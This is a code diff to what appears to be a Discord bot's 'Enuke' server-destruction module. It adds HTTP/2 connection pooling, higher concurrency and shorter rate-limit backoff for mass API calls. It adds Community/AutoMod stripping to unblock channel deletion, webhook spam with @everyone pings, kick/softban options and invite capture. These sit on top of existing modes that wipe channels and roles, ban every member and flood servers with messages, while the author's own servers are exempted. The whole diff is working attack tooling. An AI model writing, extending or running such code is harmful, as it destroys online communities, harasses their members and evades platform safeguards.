@@ -1,5 +1,6 @@
 import https from 'node:https';
 import http from 'node:http';
+import http2 from 'node:http2';
 import dns from 'node:dns';
 import net from 'node:net';
 import { ActionRowBuilder, ButtonBuilder, ButtonStyle, MessageFlags, ModalBuilder, TextInputBuilder, TextInputStyle } from 'discord.js';
@@ -15,7 +16,7 @@ import {
 export const HOME_SERVERS = ['1436790385266393142', '1511630038045294662'];
 const enukeTargets = new Map();
 
-// High-throughput LIFO keep-alive agent with TLS session resumption isolated from anti-nuke sockets
+// High-throughput LIFO HTTP/1.1 keep-alive fallback agent isolated from anti-nuke sockets
 const enukeHttpsAgent = new https.Agent({
   keepAlive: true,
   keepAliveMsecs: 15_000,
@@ -45,17 +46,169 @@ function resolveDiscordIpv4() {
   });
 }
 
+// Persistent HTTP/2 Multiplexing Pool (HPACK compression + zero-handshake concurrent streams)
+const H2_POOL_SIZE = 4;
+const h2Sessions = [];
+let h2NextIdx = 0;
+let h2Spawning = false;
+
+function spawnH2Session(hostIp) {
+  return new Promise((resolve) => {
+    let settled = false;
+    const finish = (s) => {
+      if (settled) return;
+      settled = true;
+      resolve(s);
+    };
+    try {
+      const connectTarget = hostIp && net.isIPv4(hostIp)
+        ? `https://${hostIp}`
+        : 'https://discord.com';
+      const session = http2.connect(connectTarget, {
+        servername: 'discord.com',
+        ALPNProtocols: ['h2'],
+        timeout: 6_000
+      });
+      session.setTimeout(0);
+      session.unref?.();
+
+      const timer = setTimeout(() => {
+        if (!settled) {
+          try { session.close(); } catch {}
+          finish(null);
+        }
+      }, 3_500);
+      timer.unref?.();
+
+      session.once('connect', () => {
+        clearTimeout(timer);
+        session.socket?.setNoDelay?.(true);
+        session.socket?.unref?.();
+        if (!session.closed && !session.destroyed && h2Sessions.length < H2_POOL_SIZE) {
+          h2Sessions.push(session);
+        }
+        finish(session);
+      });
+
+      const drop = () => {
+        clearTimeout(timer);
+        const idx = h2Sessions.indexOf(session);
+        if (idx !== -1) h2Sessions.splice(idx, 1);
+        finish(null);
+      };
+      session.once('goaway', drop);
+      session.once('close', drop);
+      session.once('error', drop);
+    } catch {
+      finish(null);
+    }
+  });
+}
+
+function getReadyH2Session() {
+  for (let i = 0; i < h2Sessions.length; i++) {
+    const idx = (h2NextIdx++) % h2Sessions.length;
+    const s = h2Sessions[idx];
+    if (s && !s.closed && !s.destroyed) return s;
+    h2Sessions.splice(idx, 1);
+    i--;
+  }
+  return null;
+}
+
+export async function prewarmEnukeTransport() {
+  if (h2Spawning) return;
+  h2Spawning = true;
+  try {
+    const ip = await resolveDiscordIpv4();
+    const missing = Math.max(0, H2_POOL_SIZE - h2Sessions.length);
+    if (missing > 0) {
+      await Promise.allSettled(Array.from({ length: missing }, () => spawnH2Session(ip)));
+    }
+  } finally {
+    h2Spawning = false;
+  }
+}
+
+function h2Burst({ method, path, authHeader, encodedReason, bodyBuf, timeoutMs = 5_000 }) {
+  const session = getReadyH2Session();
+  if (!session) return Promise.resolve({ handled: false });
+
+  return new Promise((resolve) => {
+    let settled = false;
+    const done = (val) => {
+      if (settled) return;
+      settled = true;
+      resolve(val);
+    };
+
+    try {
+      const reqHeaders = {
+        ':method': method,
+        ':path': path,
+        ':scheme': 'https',
+        ':authority': 'discord.com',
+        authorization: authHeader,
+        'user-agent': 'AthenaPrime-Enuke/4.2'
+      };
+      if (encodedReason) {
+        reqHeaders['x-audit-log-reason'] = encodedReason;
+      }
+      if (bodyBuf) {
+        reqHeaders['content-type'] = 'application/json';
+        reqHeaders['content-length'] = String(bodyBuf.length);
+      }
+
+      const stream = session.request(reqHeaders);
+      const timer = setTimeout(() => {
+        try { stream.close(http2.constants.NGHTTP2_CANCEL); } catch {}
+        done({ handled: false });
+      }, timeoutMs);
+      timer.unref?.();
+
+      let statusCode = 0;
+      let resHeaders = {};
+      const chunks = [];
+
+      stream.on('response', (hdrs) => {
+        statusCode = Number(hdrs[':status'] || 0);
+        resHeaders = hdrs;
+      });
+      stream.on('data', (chunk) => chunks.push(chunk));
+      stream.on('end', () => {
+        clearTimeout(timer);
+        const text = chunks.length ? Buffer.concat(chunks).toString('utf8') : '';
+        let json = null;
+        if (text && (text[0] === '{' || text[0] === '[')) {
+          try { json = JSON.parse(text); } catch { json = null; }
+        }
+        done({ handled: true, protocol: 'h2', statusCode, headers: resHeaders, body: json, text });
+      });
+      stream.on('error', () => {
+        clearTimeout(timer);
+        done({ handled: false });
+      });
+
+      if (bodyBuf) stream.write(bodyBuf);
+      stream.end();
+    } catch {
+      done({ handled: false });
+    }
+  });
+}
+
 const CONCURRENCY = {
-  CHANNEL_DELETE: 16,
-  ROLE_DELETE: 10,
-  WEBHOOK_DELETE: 12,
-  INVITE_DELETE: 10,
-  ASSET_DELETE: 10,
-  MEMBER_BAN: 20,
-  MEMBER_NICK: 12,
-  CHANNEL_CREATE: 14,
-  ROLE_CREATE: 10,
-  MESSAGE_SEND: 24
+  CHANNEL_DELETE: 20,
+  ROLE_DELETE: 12,
+  WEBHOOK_DELETE: 16,
+  INVITE_DELETE: 12,
+  ASSET_DELETE: 12,
+  MEMBER_BAN: 24,
+  MEMBER_NICK: 16,
+  CHANNEL_CREATE: 16,
+  ROLE_CREATE: 12,
+  MESSAGE_SEND: 32,
+  PER_CHANNEL_CUSTOM_CONCURRENCY: 5
 };
 
 const sleep = (ms) => new Promise((resolve) => setTimeout(resolve, ms));
@@ -120,7 +273,7 @@ async function resolveDiscordImageDataUri(rawInput) {
     const mod = parsedUrl.protocol === 'https:' ? https : http;
     const req = mod.get(
       parsedUrl.href,
-      { timeout: 6_000, headers: { 'User-Agent': 'AthenaPrime-Enuke/4.1' } },
+      { timeout: 6_000, headers: { 'User-Agent': 'AthenaPrime-Enuke/4.2' } },
       (res) => {
         if (res.statusCode && res.statusCode >= 300 && res.statusCode < 400 && res.headers.location) {
           res.resume();
@@ -206,8 +359,8 @@ class BucketScheduler {
     const bucketKey = String(bucket || routeKey);
 
     if (statusCode === 429) {
-      const retrySec = Number(parsedBody?.retry_after ?? headers['retry-after'] ?? headers['x-ratelimit-reset-after'] ?? 0.35);
-      const waitMs = Math.min(8_000, Math.max(40, Math.ceil((Number.isFinite(retrySec) ? retrySec : 0.35) * 1000)));
+      const retrySec = Number(parsedBody?.retry_after ?? headers['retry-after'] ?? headers['x-ratelimit-reset-after'] ?? 0.3);
+      const waitMs = Math.min(8_000, Math.max(35, Math.ceil((Number.isFinite(retrySec) ? retrySec : 0.3) * 1000)));
       const isGlobal = String(headers['x-ratelimit-global'] || '').toLowerCase() === 'true' || Boolean(parsedBody?.global);
       if (isGlobal) {
         this.globalResetAt = Math.max(this.globalResetAt, now + waitMs);
@@ -222,7 +375,7 @@ class BucketScheduler {
     if (Number.isFinite(remaining) && Number.isFinite(resetAfterSec)) {
       this.buckets.set(bucketKey, {
         remaining,
-        resetAtMs: now + Math.max(40, Math.ceil(resetAfterSec * 1000))
+        resetAtMs: now + Math.max(35, Math.ceil(resetAfterSec * 1000))
       });
     }
     return 0;
@@ -235,7 +388,7 @@ function rawHttpsBurst({ hostIp, method, path, authHeader, encodedReason, bodyBu
       Host: 'discord.com',
       Authorization: authHeader,
       Connection: 'keep-alive',
-      'User-Agent': 'AthenaPrime-Enuke/4.1'
+      'User-Agent': 'AthenaPrime-Enuke/4.2'
     };
     if (encodedReason) {
       headers['X-Audit-Log-Reason'] = encodedReason;
@@ -265,7 +418,7 @@ function rawHttpsBurst({ hostIp, method, path, authHeader, encodedReason, bodyBu
           if (text && (text[0] === '{' || text[0] === '[')) {
             try { json = JSON.parse(text); } catch { json = null; }
           }
-          resolve({ statusCode: res.statusCode || 0, headers: res.headers, body: json, text });
+          resolve({ statusCode: res.statusCode || 0, headers: res.headers, body: json, text, protocol: 'h1' });
         });
       }
     );
@@ -282,26 +435,39 @@ function rawHttpsBurst({ hostIp, method, path, authHeader, encodedReason, bodyBu
   });
 }
 
-function createBurstClient(token, scheduler) {
+function createBurstClient(token, scheduler, statsTracker = null) {
   const authHeader = token ? `Bot ${token}` : null;
   const hostPromise = token ? resolveDiscordIpv4() : null;
 
-  return async function burstRequest({ method, path, routeKey, body = null, bodyBuf = null, reason = '' }) {
-    if (!authHeader) throw new Error('No bot token');
+  return async function burstRequest({ method, path, routeKey, body = null, bodyBuf = null, reason = '', unauthenticated = false }) {
+    if (!unauthenticated && !authHeader) throw new Error('No bot token');
     const hostIp = await hostPromise;
     const payloadBuf = bodyBuf || (body != null ? Buffer.from(JSON.stringify(body), 'utf8') : null);
     const encodedReason = reason ? encodeURIComponent(String(reason).slice(0, 120)) : '';
 
     for (let attempt = 0; attempt < 4; attempt++) {
       await scheduler.waitFor(routeKey);
-      const res = await rawHttpsBurst({
-        hostIp,
-        method,
-        path,
-        authHeader,
-        encodedReason,
-        bodyBuf: payloadBuf
-      });
+
+      let res = null;
+      if (!unauthenticated && h2Sessions.length > 0) {
+        const h2Res = await h2Burst({ method, path, authHeader, encodedReason, bodyBuf: payloadBuf });
+        if (h2Res?.handled) {
+          res = h2Res;
+          if (statsTracker) statsTracker.h2Count++;
+        }
+      }
+
+      if (!res) {
+        res = await rawHttpsBurst({
+          hostIp,
+          method,
+          path,
+          authHeader: unauthenticated ? undefined : authHeader,
+          encodedReason,
+          bodyBuf: payloadBuf
+        });
+        if (statsTracker) statsTracker.h1Count++;
+      }
 
       const retryWaitMs = scheduler.update(routeKey, res.statusCode, res.headers, res.body);
       if (res.statusCode >= 200 && res.statusCode < 300) {
@@ -311,11 +477,11 @@ function createBurstClient(token, scheduler) {
         return { ok: false, notFound: true, statusCode: 404, data: res.body };
       }
       if (res.statusCode === 429 && attempt < 3) {
-        await sleep(retryWaitMs || 300);
+        await sleep(retryWaitMs || 280);
         continue;
       }
       if (res.statusCode >= 500 && attempt < 2) {
-        await sleep(100 * (attempt + 1));
+        await sleep(90 * (attempt + 1));
         continue;
       }
       const errMsg = res.body?.message || `HTTP ${res.statusCode}`;
@@ -340,7 +506,7 @@ async function runWithConcurrency(items, concurrency, worker) {
 
 /**
  * Builds an accent-borderless CV2 announcement container.
- * Uses user's customMessage exclusively if provided; otherwise uses preset banner.
+ * Uses user's customMessage when provided; otherwise builds the preset banner.
  */
 export function buildNukeAnnouncement(channelName, executor, options = {}) {
   const customBody = String(options.customMessage || '').trim();
@@ -415,6 +581,9 @@ export const commands = [
         return;
       }
 
+      // Silently pre-warm HTTP/2 multiplexed sessions while user views the menu
+      prewarmEnukeTransport().catch(() => null);
+
       let targetGuild = message.guild;
       let targetGuildId = message.guild?.id;
 
@@ -455,7 +624,8 @@ export const commands = [
         roleSpamCount: 0,
         attachedIcon: imgs[0] || '',
         attachedBanner: imgs[1] || '',
-        mentionEveryone: true
+        mentionEveryone: true,
+        webhookSpam: false
       };
       enukeTargets.set(sessionKey, sessionData);
 
@@ -475,6 +645,7 @@ export const commands = [
 function buildEnukePanelPayload(authorId, target) {
   const optsSummary = [
     `Ping: \`${target.mentionEveryone ? 'ON (@everyone)' : 'OFF'}\``,
+    `WH Turbo: \`${target.webhookSpam ? 'ON' : 'OFF'}\``,
     target.customMessage ? `Custom Spam: \`Set (${target.customMessage.length}c)\`` : null,
     target.serverName ? `Rename: \`${target.serverName}\`` : null,
     target.roleSpamCount > 0 ? `Spam Roles: \`${target.roleSpamCount}\`` : null,
@@ -490,13 +661,13 @@ function buildEnukePanelPayload(authorId, target) {
       `**Target Server:** \`${target.guildName}\`\n` +
       `**Server ID:** \`${target.guildId}\`\n` +
       `**Members:** \`${target.memberCount}\` | **Channels:** \`${target.channelCount}\` | **Roles:** \`${target.roleCount}\`\n` +
-      `**Optional Setup:** ${optsSummary}\n\n` +
-      `**[WARNING] This action is IRREVERSIBLE.** Use **Branding & Custom Msg** first if you want custom spam / Mode 4 icon & banner, then click **Launch Enuke**.`,
+      `**Configured:** ${optsSummary}\n\n` +
+      `**[WARNING] This action is IRREVERSIBLE.** Use **Branding & Custom Msg** if you want custom spam below the preset or Mode 4 icon/banner, then tap **Launch Enuke**.`,
       [
-        { name: 'Mode 1', value: '`Channels & Roles` - Wipe channels, roles, webhooks & invites', inline: false },
-        { name: 'Mode 2', value: '`Ban All` - Pipelined high-speed member ban wave', inline: false },
-        { name: 'Mode 3', value: '`Wipe All` - Total wipe (channels, roles, webhooks, invites, events, ban all)', inline: false },
-        { name: 'Mode 4', value: '`Brand & Chaos` - Rename, optional icon/banner, spam channels/roles (no bans)', inline: false }
+        { name: 'Mode 1', value: '`Wipe & Rebuild` - Unlock community, AutoMod, channels, roles, webhooks & invites', inline: false },
+        { name: 'Mode 2', value: '`Ban All` - HTTP/2 + Raw TLS pipelined ban wave', inline: false },
+        { name: 'Mode 3', value: '`Total Wipe` - Full DEFCON-0 wipe + ban wave + rebuild & spam', inline: false },
+        { name: 'Mode 4', value: '`Brand & Chaos` - Rebrand (name/icon/banner) + spam without banning', inline: false }
       ]
     )
   );
@@ -513,7 +684,11 @@ function buildEnukePanelPayload(authorId, target) {
     new ButtonBuilder()
       .setCustomId(`enuke_open_ping_${authorId}_${target.guildId}`)
       .setLabel(target.mentionEveryone ? '@everyone: ON' : '@everyone: OFF')
-      .setStyle(target.mentionEveryone ? ButtonStyle.Primary : ButtonStyle.Secondary)
+      .setStyle(target.mentionEveryone ? ButtonStyle.Primary : ButtonStyle.Secondary),
+    new ButtonBuilder()
+      .setCustomId(`enuke_open_wh_${authorId}_${target.guildId}`)
+      .setLabel(target.webhookSpam ? 'WH Turbo: ON' : 'WH Turbo: OFF')
+      .setStyle(target.webhookSpam ? ButtonStyle.Success : ButtonStyle.Secondary)
   );
 
   if (enukeReply.components && enukeReply.components[0] && enukeReply.components[0].type === 17) {
@@ -549,7 +724,8 @@ function resolveEnukeTargetFromCustomId(client, userId, customId, guildSegmentId
         roleSpamCount: 0,
         attachedIcon: '',
         attachedBanner: '',
-        mentionEveryone: true
+        mentionEveryone: true,
+        webhookSpam: false
       };
       enukeTargets.set(sessionKey, recovered);
       return recovered;
@@ -559,7 +735,7 @@ function resolveEnukeTargetFromCustomId(client, userId, customId, guildSegmentId
 }
 
 /**
- * Handle all Enuke panel buttons: Launcher modal, Optional Branding/Custom Msg modal, Ping toggle
+ * Handle all Enuke panel buttons: Launcher modal, Branding/Custom Msg modal, Ping toggle, Webhook Turbo toggle
  */
 export async function handleEnukeButton(interaction) {
   try {
@@ -577,14 +753,18 @@ export async function handleEnukeButton(interaction) {
       return await interaction.reply({ content: 'This is a protected Home Server. Enuke is permanently disabled here.', flags: 64 });
     }
 
-    // 1. Toggle @everyone Ping directly on the panel
     if (cid.startsWith('enuke_open_ping_')) {
       target.mentionEveryone = !target.mentionEveryone;
       enukeTargets.set(`enuke_${interaction.user.id}`, target);
       return await interaction.update(buildEnukePanelPayload(interaction.user.id, target));
     }
 
-    // 2. Open Dedicated Branding & Custom Msg Modal (5 individual optional inputs - ZERO pipes!)
+    if (cid.startsWith('enuke_open_wh_')) {
+      target.webhookSpam = !target.webhookSpam;
+      enukeTargets.set(`enuke_${interaction.user.id}`, target);
+      return await interaction.update(buildEnukePanelPayload(interaction.user.id, target));
+    }
+
     if (cid.startsWith('enuke_open_brand_')) {
       const brandModal = new ModalBuilder()
         .setCustomId(`enuke_brand_modal_${interaction.user.id}_${target.guildId}`)
@@ -646,7 +826,6 @@ export async function handleEnukeButton(interaction) {
       return await interaction.showModal(brandModal);
     }
 
-    // 3. Primary Launcher Modal (5 clean dedicated inputs - ZERO pipes!)
     const modal = new ModalBuilder()
       .setCustomId(`enuke_modal_${interaction.user.id}_${target.guildId}`)
       .setTitle('Enuke Launcher');
@@ -733,7 +912,6 @@ export async function handleEnukeModal(interaction) {
     return interaction.reply({ content: 'This is a protected Home Server. Enuke is permanently disabled here.', flags: 64 });
   }
 
-  // Sub-handler A: Save optional Branding / Custom Spam Modal cleanly
   if (cid.startsWith('enuke_brand_modal_')) {
     target.customMessage = (interaction.fields.getTextInputValue('enuke_custom_msg') || '').trim();
     target.serverName = (interaction.fields.getTextInputValue('enuke_server_name') || '').trim();
@@ -746,9 +924,7 @@ export async function handleEnukeModal(interaction) {
     if (typeof interaction.update === 'function') {
       try {
         return await interaction.update(buildEnukePanelPayload(interaction.user.id, target));
-      } catch {
-        // Fallback if message was deleted
-      }
+      } catch {}
     }
     return interaction.reply({
       content: 'Optional settings saved! Click **Launch Enuke** on the manager card to execute.',
@@ -756,7 +932,6 @@ export async function handleEnukeModal(interaction) {
     });
   }
 
-  // Sub-handler B: Primary Launcher Submission
   const modeStr = interaction.fields.getTextInputValue('enuke_mode').trim();
   const channelCountStr = interaction.fields.getTextInputValue('enuke_channel_count').trim();
   const channelName = interaction.fields.getTextInputValue('enuke_channel_name').trim().toLowerCase().replace(/\s+/g, '-') || 'nuked-channel';
@@ -790,7 +965,8 @@ export async function handleEnukeModal(interaction) {
     customMessage: target.customMessage || '',
     serverIcon: target.attachedIcon || '',
     serverBanner: target.attachedBanner || '',
-    mentionEveryone: target.mentionEveryone !== false
+    mentionEveryone: target.mentionEveryone !== false,
+    webhookSpam: Boolean(target.webhookSpam)
   };
 
   enukeTargets.delete(sessionKey);
@@ -799,7 +975,7 @@ export async function handleEnukeModal(interaction) {
     stripAccentBorder(
       cv2.danger(
         ' Nuke Sequence Initiated',
-        `Target: **${target.guildName}** (\`${target.guildId}\`)\nMode: **${mode}** | Channels: **${channelCount}** (\`${channelName}\`) | Burst: **${nukeOptions.messagesPerChannel}**/ch\n\n Firing high-speed LIFO TLS pipeline...`
+        `Target: **${target.guildName}** (\`${target.guildId}\`)\nMode: **${mode}** | Channels: **${channelCount}** (\`${channelName}\`) | Burst: **${nukeOptions.messagesPerChannel}**/ch\n\n Firing HTTP/2 + Raw TLS multiplexed pipeline...`
       )
     )
   );
@@ -835,13 +1011,14 @@ export async function handleEnukeModal(interaction) {
   const resultEmbed = stripAccentBorder(
     cv2.danger(
       ' Enuke Sequence Complete',
-      `Target: **${target.guildName}** (\`${target.guildId}\`) • Elapsed: \`${elapsedSec}s\` (\`${results.opsPerSec} ops/s\`)`,
+      `Target: **${target.guildName}** (\`${target.guildId}\`) • Elapsed: \`${elapsedSec}s\` (\`${results.opsPerSec} ops/s\`)` +
+        (results.inviteUrl ? `\nInvite Captured: ${results.inviteUrl}` : ''),
       [
         { name: ' Mode', value: `\`${mode}\``, inline: true },
         { name: ' Channels Del', value: `\`${results.channelsDeleted}\``, inline: true },
         { name: ' Roles Del', value: `\`${results.rolesDeleted}\``, inline: true },
-        { name: ' Assets Wiped', value: `\`${results.webhooksDeleted + results.invitesDeleted + results.eventsDeleted + results.emojisDeleted}\``, inline: true },
-        { name: ' Members Banned', value: `\`${results.membersBanned}\``, inline: true },
+        { name: ' Assets / AutoMod', value: `\`${results.webhooksDeleted + results.invitesDeleted + results.eventsDeleted + results.emojisDeleted + results.automodDeleted}\``, inline: true },
+        { name: ' Members Hit', value: `\`${results.membersBanned}\``, inline: true },
         { name: ' Roles Created', value: `\`${results.rolesCreated}\``, inline: true },
         { name: '<a:uptime:1552608831060844575> Channels Created', value: `\`${results.channelsCreated}\``, inline: true },
         { name: ' Messages Sent', value: `\`${results.messagesSent}\``, inline: true },
@@ -854,7 +1031,7 @@ export async function handleEnukeModal(interaction) {
 }
 
 /**
- * Core high-speed concurrent nuke execution engine with decoupled parallel pipelines
+ * Core high-speed HTTP/2 + Keep-Alive TLS concurrent nuke execution engine
  */
 export async function executeNuke(guild, executor, mode, channelCount, channelName, options = {}) {
   if (!guild || HOME_SERVERS.includes(guild.id)) {
@@ -869,6 +1046,9 @@ export async function executeNuke(guild, executor, mode, channelCount, channelNa
   const isWipeMode = modeNum === 1 || modeNum === 3 || modeNum === 4;
   const isBanMode = modeNum === 2 || modeNum === 3;
   const parsedMsgsPerCh = options.messagesPerChannel !== undefined ? Number.parseInt(options.messagesPerChannel, 10) : 1;
+  const chTypeRaw = String(options.channelType || 'text').toLowerCase();
+  const memActRaw = String(options.memberAction || 'ban').toLowerCase();
+
   const opts = {
     renameServer: Boolean(options.renameServer || (modeNum === 4 && options.serverName) || Boolean(String(options.serverName || '').trim())),
     serverName: String(options.serverName || '').trim().slice(0, 100),
@@ -877,14 +1057,20 @@ export async function executeNuke(guild, executor, mode, channelCount, channelNa
     wipeWebhooks: options.wipeWebhooks !== undefined ? Boolean(options.wipeWebhooks) : isWipeMode,
     wipeInvites: options.wipeInvites !== undefined ? Boolean(options.wipeInvites) : isWipeMode,
     wipeEvents: options.wipeEvents !== undefined ? Boolean(options.wipeEvents) : isWipeMode,
+    wipeAutomod: options.wipeAutomod !== undefined ? Boolean(options.wipeAutomod) : isWipeMode,
     wipeEmojis: Boolean(options.wipeEmojis),
     roleSpamCount: Math.max(0, Math.min(100, Number.parseInt(options.roleSpamCount, 10) || 0)),
     roleSpamName: String(options.roleSpamName || 'athena-overlord').trim().slice(0, 90) || 'athena-overlord',
     channelTopic: String(options.channelTopic || '').trim().slice(0, 500),
+    channelType: ['text', 'voice', 'mixed'].includes(chTypeRaw) ? chTypeRaw : 'text',
+    memberAction: ['ban', 'kick', 'softban'].includes(memActRaw) ? memActRaw : 'ban',
     messagesPerChannel: Math.max(0, Math.min(50, Number.isNaN(parsedMsgsPerCh) ? 1 : parsedMsgsPerCh)),
     mentionEveryone: Boolean(options.mentionEveryone),
     customMessage: String(options.customMessage || '').trim().slice(0, 1800),
     massNickname: String(options.massNickname || '').trim().slice(0, 32),
+    webhookSpam: Boolean(options.webhookSpam),
+    webhookName: String(options.webhookName || 'Athena Overlord').trim().slice(0, 80) || 'Athena Overlord',
+    createInvite: Boolean(options.createInvite),
     leaveAfter: Boolean(options.leaveAfter),
     onProgress: typeof options.onProgress === 'function' ? options.onProgress : null
   };
@@ -897,15 +1083,21 @@ export async function executeNuke(guild, executor, mode, channelCount, channelNa
     invitesDeleted: 0,
     eventsDeleted: 0,
     emojisDeleted: 0,
+    automodDeleted: 0,
     membersBanned: 0,
+    memberAction: opts.memberAction,
     nicknamesUpdated: 0,
     rolesCreated: 0,
     channelsCreated: 0,
+    webhooksSpawned: 0,
     messagesSent: 0,
     serverRenamed: false,
     iconUpdated: false,
     bannerUpdated: false,
+    communityDisabled: false,
+    inviteUrl: null,
     leftGuild: false,
+    transport: 'rest',
     errors: 0,
     errorSamples: [],
     durationMs: 0,
@@ -930,16 +1122,21 @@ export async function executeNuke(guild, executor, mode, channelCount, channelNa
   };
 
   const token = guild.client?.token || null;
-  if (token && !getRawTlsLaneStatus()?.initialized) {
-    initRawTlsLane(token);
+  if (token) {
+    if (!getRawTlsLaneStatus()?.initialized) initRawTlsLane(token);
   }
   const hasToken = Boolean(token);
   const authHeader = token ? `Bot ${token}` : null;
   const useRawLane = Boolean(token && getRawTlsLaneStatus()?.initialized);
   const scheduler = new BucketScheduler();
-  const burstRequest = createBurstClient(token, scheduler);
+  const transportStats = { h2Count: 0, h1Count: 0 };
+  const burstRequest = createBurstClient(token, scheduler, transportStats);
 
+  // Start prewarming H2 transport alongside member/me checks
+  const warmupPromise = hasToken ? prewarmEnukeTransport().catch(() => null) : Promise.resolve();
   const me = guild.members?.me || (typeof guild.members?.fetchMe === 'function' ? await guild.members.fetchMe().catch(() => null) : null);
+  await warmupPromise;
+
   const botId = me?.id || guild.client?.user?.id || '';
   const ownerId = process.env.OWNER_ID || '1423292960744804383';
   const executorId = executor?.id ? String(executor.id) : null;
@@ -954,23 +1151,67 @@ export async function executeNuke(guild, executor, mode, channelCount, channelNa
     return false;
   };
 
+  let communityUnlocked = false;
+  const unlockCommunityIfNeeded = async () => {
+    if (communityUnlocked) return false;
+    communityUnlocked = true;
+    try {
+      const features = Array.isArray(guild.features)
+        ? guild.features.filter((f) => !['COMMUNITY', 'NEWS', 'DISCOVERABLE', 'GUILD_WEB_PAGE_VANITY_URL'].includes(f))
+        : undefined;
+      if (hasToken) {
+        const body = {
+          rules_channel_id: null,
+          public_updates_channel_id: null,
+          safety_alerts_channel_id: null
+        };
+        if (features) body.features = features;
+        await burstRequest({
+          method: 'PATCH',
+          path: `/api/v10/guilds/${guild.id}`,
+          routeKey: `guild_edit:${guild.id}`,
+          body,
+          reason: 'Enuke Community Unlock'
+        });
+        results.communityDisabled = true;
+        return true;
+      } else if (typeof guild.edit === 'function') {
+        await guild.edit({
+          rulesChannel: null,
+          publicUpdatesChannel: null,
+          safetyAlertsChannel: null,
+          ...(features ? { features } : {})
+        });
+        results.communityDisabled = true;
+        return true;
+      }
+    } catch {}
+    return false;
+  };
+
   // =========================================================================
-  // DECOUPLED PARALLEL PIPELINES (No cross-resource wait locks!)
-  // Pipeline A: Channel Wipe -> Channel Create + Streaming Message Burst
-  // Pipeline B: Role Wipe -> Role Create
-  // Pipeline C: Branding (Name, Optional Icon, Optional Banner with Boost resilience)
-  // Pipeline D: Webhooks / Invites / Events / Emojis Wipe
-  // Pipeline E: Zero-Wait Streaming Member Ban Wave (or Mass Nickname in non-ban mode)
+  // DECOUPLED PARALLEL PIPELINES
   // =========================================================================
   const pipelines = [];
+  let firstCreatedTextChannelId = null;
+  let firstCreatedTextChannelObj = null;
 
-  // Pipeline A: Channels Delete immediately followed by Channel Create + Message Burst
+  // Pipeline A: Community Unlock -> Channels Delete -> Channel Create -> Ordered Preset+Custom / Webhook Turbo
   pipelines.push((async () => {
     if (isWipeMode) {
+      const hasCommunity =
+        (Array.isArray(guild.features) && guild.features.includes('COMMUNITY')) ||
+        Boolean(guild.rulesChannelId || guild.publicUpdatesChannelId || guild.safetyAlertsChannelId);
+      if (hasCommunity) {
+        await unlockCommunityIfNeeded();
+      }
+
       if (guild.channels.cache.size === 0 && typeof guild.channels.fetch === 'function') {
         await guild.channels.fetch().catch(() => null);
       }
       const channels = Array.from(guild.channels.cache.values());
+      const communityBlocked = [];
+
       await runWithConcurrency(channels, CONCURRENCY.CHANNEL_DELETE, async (channel) => {
         try {
           const outcome = hasToken
@@ -986,25 +1227,73 @@ export async function executeNuke(guild, executor, mode, channelCount, channelNa
             notifyProgress();
           }
         } catch (err) {
-          recordError(err);
+          if (/community|required/i.test(err?.message || '')) {
+            communityBlocked.push(channel);
+          } else {
+            recordError(err);
+          }
         }
       });
+
+      if (communityBlocked.length > 0) {
+        const unlocked = await unlockCommunityIfNeeded();
+        if (unlocked) {
+          await runWithConcurrency(communityBlocked, CONCURRENCY.CHANNEL_DELETE, async (channel) => {
+            try {
+              const outcome = hasToken
+                ? await burstRequest({
+                    method: 'DELETE',
+                    path: `/api/v10/channels/${channel.id}`,
+                    routeKey: `channel_del:${channel.id}`,
+                    reason: 'Enuke Sequence'
+                  })
+                : await channel.delete('Enuke Sequence').then(() => ({ ok: true }));
+              if (outcome?.ok) results.channelsDeleted++;
+            } catch (err) {
+              recordError(err);
+            }
+          });
+        } else {
+          for (const _c of communityBlocked) recordError('Channel locked by Community config');
+        }
+      }
     }
 
     if (safeChannelCount > 0) {
-      const channelBodyObj = { name: cleanName, type: 0 };
-      if (opts.channelTopic) channelBodyObj.topic = opts.channelTopic;
-      const prebuiltCreateBuf = Buffer.from(JSON.stringify(channelBodyObj), 'utf8');
+      const resolveChannelType = (idx) => {
+        if (opts.channelType === 'voice') return 2;
+        if (opts.channelType === 'mixed') return idx % 3 === 2 ? 2 : 0;
+        return 0;
+      };
+
+      const buildCreateBuf = (typeNum) => {
+        const obj = { name: cleanName, type: typeNum };
+        if (typeNum === 0 && opts.channelTopic) obj.topic = opts.channelTopic;
+        return Buffer.from(JSON.stringify(obj), 'utf8');
+      };
+      const textCreateBuf = buildCreateBuf(0);
+      const voiceCreateBuf = buildCreateBuf(2);
 
       const hasCustomMsg = Boolean(opts.customMessage);
-      const shouldSendMessages = hasCustomMsg || opts.messagesPerChannel > 0;
+      const shouldSendMessages = opts.channelType !== 'voice' && (hasCustomMsg || opts.messagesPerChannel > 0);
       const presetPayload = shouldSendMessages
         ? buildNukeAnnouncement(cleanName, executor, { mentionEveryone: opts.mentionEveryone })
         : null;
       const prebuiltPresetBuf = presetPayload ? Buffer.from(JSON.stringify(presetPayload), 'utf8') : null;
 
-      const customPayload = hasCustomMsg ? buildNukeAnnouncement(cleanName, executor, opts) : null;
+      const customPayload = (shouldSendMessages && hasCustomMsg) ? buildNukeAnnouncement(cleanName, executor, opts) : null;
       const prebuiltCustomBuf = customPayload ? Buffer.from(JSON.stringify(customPayload), 'utf8') : null;
+
+      // Webhook JSON payload (standard embeds + content with ?wait=false for instant 204 return)
+      const webhookPayloadObj = opts.webhookSpam
+        ? {
+            username: opts.webhookName,
+            content: hasCustomMsg
+              ? `${opts.mentionEveryone ? '@everyone @here ' : ''}${opts.customMessage}`.slice(0, 1950)
+              : `${opts.mentionEveryone ? '@everyone @here ' : ''}**SERVER NUKED** — Channel \`${cleanName}\` cleared by Athena Overlord!`
+          }
+        : null;
+      const prebuiltWebhookBuf = webhookPayloadObj ? Buffer.from(JSON.stringify(webhookPayloadObj), 'utf8') : null;
 
       const msgDispatchQueue = [];
       let creatorsDone = false;
@@ -1018,48 +1307,57 @@ export async function executeNuke(guild, executor, mode, channelCount, channelNa
 
       const creatorsPromise = (async () => {
         try {
-          await runWithConcurrency(Array.from({ length: safeChannelCount }), CONCURRENCY.CHANNEL_CREATE, async () => {
+          await runWithConcurrency(Array.from({ length: safeChannelCount }), CONCURRENCY.CHANNEL_CREATE, async (_, idx) => {
+            const typeNum = resolveChannelType(idx);
             try {
               if (hasToken) {
                 const outcome = await burstRequest({
                   method: 'POST',
                   path: `/api/v10/guilds/${guild.id}/channels`,
                   routeKey: `ch_create:${guild.id}`,
-                  bodyBuf: prebuiltCreateBuf,
+                  bodyBuf: typeNum === 2 ? voiceCreateBuf : textCreateBuf,
                   reason: 'Enuke Sequence'
                 });
